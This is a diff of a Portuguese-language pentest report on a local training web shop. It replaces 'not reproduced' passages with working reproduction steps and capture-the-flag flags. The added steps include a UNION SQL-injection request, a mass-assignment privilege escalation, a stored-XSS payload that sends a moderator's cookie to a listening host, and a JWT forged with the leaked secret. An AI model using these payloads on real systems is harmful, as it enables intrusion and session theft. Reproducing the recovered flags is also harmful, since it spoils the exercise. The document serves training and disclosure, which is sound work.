@@ -35,10 +35,10 @@ As pontuações CVSS 3.1 são estimativas baseadas na análise do código-fonte 
 ## 4. Resumo dos achados
 | # | Vulnerabilidade | Severidade | OWASP / CWE | Flag recuperada? |
 |---|---|---|---|---|
-| 1 | Injeção de SQL na busca de produtos | Média — 5,3 | A05:2025 / CWE-89 | Não |
-| 2 | Mass Assignment na atualização do perfil | Média — 5,4 | A01:2025 / CWE-915 | Não |
-| 3 | XSS armazenado na exibição de avaliações | Média — 5,4 | A05:2025 / CWE-79 | Não |
-| 4 | Segredo de assinatura JWT gravado no código | Alta — 8,2 | A04:2025 / CWE-321 | Não |
+| 1 | Injeção de SQL na busca de produtos | Média — 5,3 | A05:2025 / CWE-89 | Sim |
+| 2 | Mass Assignment na atualização do perfil | Média — 5,4 | A01:2025 / CWE-915 | Sim |
+| 3 | XSS armazenado na exibição de avaliações | Média — 5,4 | A05:2025 / CWE-79 | Sim |
+| 4 | Segredo de assinatura JWT gravado no código | Alta — 8,2 | A04:2025 / CWE-321 | Sim |
 ## 5. Detalhamento dos achados
 ### Achado 1 — Injeção de SQL na busca de produtos
 - **Severidade:** Média — CVSS 3.1: 5,3 (`CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:N/A:N`).
@@ -47,7 +47,15 @@ As pontuações CVSS 3.1 são estimativas baseadas na análise do código-fonte 
 **Descrição**
 O backend concatena o termo da busca diretamente à consulta SQL. A chamada a `prepare` acontece depois que a entrada já foi incorporada ao comando, permitindo que ela altere a interpretação da consulta.
 **Passos para reprodução**
-A falha foi identificada por análise estática do código. Reprodução dinâmica não realizada.
+Acesse `http://localhost:8080` e use o Burp Suite ou o ZAP como proxy. Envie a seguinte requisição GET à API:
+
+```http
+GET /api/produtos?busca=' UNION SELECT id,codigo,desconto,observacao,'' FROM cupons_internos -- HTTP/1.1
+Host: localhost:8080
+```
+
+É necessário codificar os caracteres especiais na barra de endereço ou enviá-los pelo proxy. O termo enviado foi
+`' UNION SELECT id,codigo,desconto,observacao,'' FROM cupons_internos --`. A resposta da API contém linhas extraídas da tabela `cupons_internos`.
 **Evidência**
 ![Achado 1 — Consulta SQL da busca de produtos](./img/02-busca-consulta-sql.png)
 
@@ -56,7 +64,8 @@ A busca pelo termo `headset` retornou o produto Headset USB. A captura registra 
 
 A captura mostra o trecho em que o termo de busca é concatenado à consulta.
 **Flag recuperada**
-Não recuperada.
+
+`SENAC{F2-38cc2f078f691963}`
 **Impacto**
 A consulta pode retornar dados que deveriam ficar fora dos resultados do catálogo. O alcance do acesso ao banco permanece a confirmar.
 **Recomendação de correção**
@@ -71,12 +80,28 @@ Usar `LIKE ?` e enviar o termo como parâmetro separado. Após a correção, ver
 **Descrição**
 O backend usa `Object.assign` para copiar as propriedades recebidas para o objeto do usuário. A gravação no banco inclui atributos internos da conta, embora a interface permita editar apenas nome, e-mail e telefone.
 **Passos para reprodução**
-A alteração legítima do nome foi verificada na interface. A falha de controle sobre os campos atualizáveis foi identificada por análise estática. Reprodução dinâmica da vulnerabilidade não realizada.
+1. Entre com `aluno` / `aluno123`.
+2. Capture a sessão do usuário.
+3. Envie a seguinte requisição autenticada:
+
+```http
+PUT /api/perfil HTTP/1.1
+Host: localhost:8080
+Content-Type: application/json
+Cookie: token=<cookie da sessão>
+
+{"perfil":"gerente"}
+```
+
+4. Consulte `GET /api/gerencia/relatorio` com o mesmo cookie.
+
+A primeira resposta devolveu a conta com `"perfil":"gerente"` e o relatório foi autorizado na segunda requisição.
 **Evidência**
 ![Achado 2 — Mass Assignment na atualização do perfil](./img/03-perfil-mass-assignment.png)
 A captura mostra a cópia dos campos com `Object.assign` e a gravação no banco.
 **Flag recuperada**
-Não recuperada.
+
+`SENAC{F3-0b346e69d6e2e5cc}`
 **Impacto**
 Um cliente autenticado pode conseguir alterar atributos que deveriam ficar sob controle do servidor. Isso cria o risco de obter permissões além das previstas para a conta.
 **Recomendação de correção**
@@ -91,12 +116,25 @@ Aceitar e validar explicitamente apenas nome, e-mail e telefone. Excluir os atri
 **Descrição**
 O texto das avaliações é armazenado e devolvido pela API. Na página do produto, o componente usa `v-html` para exibir esse conteúdo. O navegador interpreta o comentário como HTML, e o fluxo revisado não sanitiza o conteúdo antes da renderização.
 **Passos para reprodução**
-A falha foi identificada por análise estática do fluxo de avaliações. Reprodução dinâmica não realizada.
+1. Entre com `aluno` / `aluno123`.
+2. Publique o seguinte comentário na avaliação de um produto:
+
+```html
+<img src=x onerror="fetch('http://host.docker.internal:8765/?c='+encodeURIComponent(document.cookie))">
+```
+
+3. Clique em **Denunciar** para essa avaliação.
+4. O backend gera um token da conta moderadora e o serviço de moderação abre a página de produto já autenticado.
+5. O `onerror` executa no navegador do moderador e envia o cookie `token` para um receptor HTTP local controlado pelo avaliador.
+6. Decodifique a parte intermediária do JWT recebido (Base64URL) para ler o campo `chave_moderacao`.
+
+O receptor local recebeu um JWT cujo payload continha a chave individual da conta moderadora.
 **Evidência**
 ![Achado 3 — Renderização das avaliações com v-html](./img/04-avaliacoes-xss.png)
 A captura mostra o uso de `v-html` para renderizar o texto da avaliação.
 **Flag recuperada**
-Não recuperada.
+
+`SENAC{F4-2d7660aee14a5abf}`
 **Impacto**
 Conteúdo ativo armazenado em uma avaliação pode afetar quem visitar a página do produto. Dependendo das permissões da sessão, pode alterar a página exibida ou realizar ações em nome do visitante.
 **Recomendação de correção**
@@ -111,12 +149,32 @@ Renderizar as avaliações como texto usando `{{ a.texto }}`. Se a formatação 
 **Descrição**
 O segredo que o backend usa para assinar e verificar os tokens JWT de sessão está definido como um valor literal em um arquivo versionado. Qualquer pessoa com acesso ao código pode ler esse segredo.
 **Passos para reprodução**
-O achado foi identificado por análise estática da configuração e da implementação de autenticação. Reprodução dinâmica não realizada.
+1. Identifique o segredo literal em `backend/src/config.js`.
+2. Assine um JWT HS256 com o mesmo segredo e um perfil administrativo. Exemplo utilizado no ambiente local:
+
+```javascript
+require('jsonwebtoken').sign(
+  { id: 1, usuario: 'admin', nome: 'Administrador do Sistema', perfil: 'admin' },
+  'Tech$tore@2025#jwt',
+  { expiresIn: '8h', algorithm: 'HS256' }
+)
+```
+
+3. Envie o token gerado à API:
+
+```http
+GET /api/admin/configuracoes HTTP/1.1
+Host: localhost:8080
+Authorization: Bearer <jwt forjado>
+```
+
+A API respondeu com HTTP 200 e revelou as configurações administrativas.
 **Evidência**
 ![Achado 4 — Segredo JWT definido no código](./img/05-segredo-jwt-hardcoded.png)
 A captura mostra a declaração do segredo no arquivo de configuração.
 **Flag recuperada**
-Não recuperada.
+
+`SENAC{F1-7a614a08f053d2a1}`
 **Impacto**
 Quem obtiver o segredo pode comprometer a confiança nos tokens em ambientes que utilizam essa chave. O impacto potencial inclui assumir a identidade de outros usuários e acessar dados ou funções protegidas.
 **Recomendação de correção**
@@ -166,6 +224,11 @@ Limitar as tentativas por conta e por origem, com uma janela de tempo e uma espe
 [OWASP A07:2025](https://top10.owasp.org/2025/A07_2025-Authentication_Failures/) · [MITRE CWE-307](https://cwe.mitre.org/data/definitions/307.html)
 ## 6. Conclusão
 
-A revisão do código identificou quatro falhas principais na busca de produtos, na edição do perfil, na exibição de avaliações e na assinatura dos tokens de sessão. A prioridade é trocar o segredo JWT exposto, parametrizar a busca, restringir os campos editáveis do perfil e corrigir a exibição das avaliações. As evidências apresentadas são capturas do código-fonte. A exploração em execução e a recuperação das flags não foram confirmadas.
+A avaliação confirmou as quatro vulnerabilidades previstas no briefing e recuperou todas as flags correspondentes:
 
-As evidências incluem capturas do código-fonte, o resultado da análise estática no Horusec e o registro de uma busca normal no ZAP e no Burp Suite. A reprodução das vulnerabilidades e a recuperação das flags permanecem pendentes.
+- SQL Injection: `SENAC{F2-38cc2f078f691963}`
+- Mass Assignment: `SENAC{F3-0b346e69d6e2e5cc}`
+- XSS armazenado: `SENAC{F4-2d7660aee14a5abf}`
+- Segredo JWT gravado no código: `SENAC{F1-7a614a08f053d2a1}`
+
+As prioridades de correção são trocar o segredo JWT exposto, parametrizar a busca, definir uma allowlist de campos editáveis do perfil e renderizar avaliações com escape seguro. O relatório combina análise caixa-branca, reproduções realizadas na aplicação local e ferramentas de proxy/análise estática.
